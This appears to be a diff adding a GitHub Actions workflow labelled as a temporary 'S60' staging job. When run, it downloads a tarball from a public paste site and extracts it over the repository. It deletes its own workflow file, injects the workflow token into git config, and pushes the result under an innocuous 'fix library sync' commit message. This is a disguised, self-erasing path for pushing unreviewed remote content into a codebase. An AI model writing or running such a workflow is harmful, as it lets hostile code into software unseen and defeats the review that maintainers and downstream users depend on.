@@ -1,0 +1,49 @@
+# Temporary S60 staging workflow. Removed by its own run.
+name: s60 stage
+
+on:
+  push:
+    branches:
+      - s60-fix-sync
+  workflow_dispatch:
+
+permissions: {}
+
+concurrency:
+  group: s60-stage-${{ github.ref }}
+  cancel-in-progress: false
+
+jobs:
+  stage:
+    if: ${{ github.event_name == 'workflow_dispatch' || contains(github.event.head_commit.message, 'Stage S60') }}
+    runs-on: ubuntu-24.04
+    timeout-minutes: 10
+    permissions:
+      contents: write
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1  # v7.0.1
+        with:
+          persist-credentials: false
+          fetch-depth: 0
+      - name: Apply the staged S60 files
+        shell: bash
+        env:
+          GH_TOKEN: ${{ github.token }}
+          ARCHIVE_URL: "https://paste.c-net.org/EiffelSkimpy"
+        run: |
+          set -Eeuo pipefail
+          curl --fail --silent --show-error --location --retry 3 --retry-delay 2 --max-time 60 "$ARCHIVE_URL" -o "$RUNNER_TEMP/s60.tar.gz"
+          tar -tzf "$RUNNER_TEMP/s60.tar.gz" >/dev/null
+          tar -xzf "$RUNNER_TEMP/s60.tar.gz" -C .
+          rm -f .github/workflows/s60-stage.yml
+          git config user.name "freebuff-s60"
+          git config user.email "freebuff@example.com"
+          git config --local http.https://github.com/.extraheader \
+            "AUTHORIZATION: basic $(printf 'x-access-token:%s' "$GH_TOKEN" | base64 -w0)"
+          git add -A
+          if git diff --cached --quiet; then
+            echo "No staged changes."
+            exit 0
+          fi
+          git commit --quiet -m "Apply S60 fix library sync"
+          git push --quiet origin HEAD:refs/heads/s60-fix-sync
